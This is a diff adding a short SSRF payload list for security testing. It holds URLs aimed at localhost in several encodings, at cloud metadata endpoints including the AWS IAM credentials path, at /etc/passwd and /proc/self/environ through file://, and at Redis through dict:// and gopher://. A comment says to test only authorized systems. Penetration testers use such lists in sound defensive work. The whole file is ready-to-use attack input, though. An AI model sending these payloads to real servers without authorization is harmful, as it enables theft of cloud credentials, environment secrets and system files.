@@ -1,0 +1,22 @@
+# SSRF Payloads
+# Internal targets to test for Server-Side Request Forgery.
+# Only test on authorized systems.
+
+http://127.0.0.1/
+http://localhost/
+http://169.254.169.254/                          # AWS metadata
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://metadata.google.internal/computeMetadata/v1/  # GCP
+http://169.254.169.254/metadata/v1/              # DigitalOcean
+http://100.100.100.200/latest/meta-data/         # Alibaba Cloud
+http://[::1]/                                     # IPv6 localhost
+http://0.0.0.0/
+http://0x7f000001/                                # Hex encoding
+http://2130706433/                                # Decimal encoding
+http://127.1/                                     # Short form
+file:///etc/passwd
+file:///etc/hosts
+file:///proc/self/environ
+dict://127.0.0.1:6379/info                        # Redis
+gopher://127.0.0.1:6379/_INFO%0D%0A              # Redis via gopher
